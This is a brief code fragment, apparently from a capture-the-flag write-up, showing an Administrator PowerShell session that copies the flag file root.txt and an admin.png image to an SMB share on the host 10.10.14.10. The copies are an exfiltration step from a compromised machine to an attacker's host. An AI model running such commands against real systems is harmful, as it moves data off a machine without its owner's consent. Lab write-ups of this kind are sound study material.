+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Desktop> </span><span class="am">cp </span><span class="p">root.txt \\10.10.14.10\user\root.txt  
 PS C:\Users\Administrator\Desktop> </span><span class="am">cp </span><span class="p">..\Pictures\admin.png \\10.10.14.10\user\admin.png  
 PS C:\Users\Administrator\Desktop></span>
